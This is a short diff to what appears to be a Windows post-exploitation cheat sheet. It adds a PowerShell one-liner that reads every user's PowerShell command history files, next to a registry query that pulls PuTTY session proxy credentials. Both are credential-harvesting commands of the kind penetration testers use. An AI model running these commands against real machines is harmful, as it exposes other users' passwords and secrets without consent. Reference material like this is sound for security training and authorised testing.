@@ -68,6 +68,9 @@ ipconfig /all && netstat -ano
 
 # Retrieve Credentials from PuTTY
 reg query HKEY_CURRENT_USER\Software\SimonTatham\PuTTY\Sessions\ /f "Proxy" /s
+
+# Powershell
+foreach($user in ((ls C:\users).fullname)){cat "$user\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadline\ConsoleHost_history.txt" -ErrorAction SilentlyContinue}
 ```
 
 ## 11.3 Token Privilege Abuse
